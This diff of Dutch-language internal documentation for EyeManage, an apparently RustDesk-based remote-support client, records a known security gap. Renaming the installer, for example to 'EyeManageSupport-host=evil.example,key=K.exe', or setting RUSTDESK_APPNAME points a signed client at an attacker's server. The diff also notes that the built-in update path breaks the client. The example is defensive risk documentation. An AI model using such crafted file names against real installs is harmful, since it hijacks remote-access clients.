@@ -353,13 +353,23 @@ Wat fail-closed in de praktijk betekent:
 - Verwijderen via de MSI (Programma's en onderdelen) werkt altijd; verwijderen via
   `EyeManageSupport.exe --uninstall` niet als `custom_.txt` weg of ongeldig is. Gebruik voor
   uitrol en verwijderen dus bij voorkeur de MSI.
-- Niet afgedekt door fail-closed (bestaand gedrag van RustDesk op Windows, open punt voor
-  Richard): de server, sleutel en api-server zijn ook in te stellen via de **naam van de exe**
-  (`…host=<server>,key=<sleutel>….exe`, `src/platform/windows.rs:2174-2181`), en die wint van
-  de override uit `custom_.txt` (`src/common.rs:797`, `:1255`, `:1289`, `:2160`). Wie de
-  geïnstalleerde exe kan hernoemen (beheerder) of de installer hernoemd laat starten, kan de
-  client zo naar een andere server sturen. Dichtzetten verandert het verbindingsgedrag en is
-  daarom niet gedaan.
+- **Niet afgedekt door fail-closed: server via de exe-naam (Windows, bestaand RustDesk-gedrag;
+  besluit bij Richard).** Server, sleutel en api-server zijn ook in te stellen via de **naam van
+  de exe**, en die wint van de override uit `custom_.txt` (`src/common.rs:797`, `:1255`,
+  `:1289`, `:2160`; `src/platform/windows.rs:2174-2181`). Daarvoor is **geen beheerdersrecht
+  nodig**: een hernoemde installer of portable start volstaat, bv.
+  `EyeManageSupport-host=evil.example,key=K.exe`, of omgevingsvariabele `RUSTDESK_APPNAME`
+  met zo'n naam (`windows.rs:2177`, `src/common.rs:54`). Er is ook een variant zonder `host=`:
+  een configstring na `--` in de naam (`src/custom_server.rs:85-100`). Gevolg: ID-registratie
+  en sleutel gaan naar de server van de aanvaller, terwijl de relay de onze blijft (`relay=` uit
+  de naam wordt nergens gebruikt). Het risico is dus **een door Big Brain Systems gesigneerde
+  EyeManage-client die met de server van een aanvaller praat**, bv. via een doorgestuurde,
+  hernoemde installer. Dichtzetten verandert het verbindingsgedrag en is daarom niet gebouwd.
+- **Ingebouwd updatepad levert een client die niet start.** Het updatepad van RustDesk zet
+  `custom.txt` klaar (zonder underscore: `src/platform/windows.rs:2117` en `:3929`), terwijl
+  onze client `custom_.txt` leest. Een auto-update via dat pad levert daardoor een client op
+  zonder geldige config, en die start door fail-closed niet. **Updates altijd via onze MSI of
+  exe** (nieuwe build, zelfde installatiemap), nooit via de update-functie in de client.
 
 **Releases.** Alleen job *release-windows* heeft `contents: write`; die bouwt niets, krijgt
 geen secrets en geen Azure-toegang, en zet alleen de artifacts van de build-job in een draft.
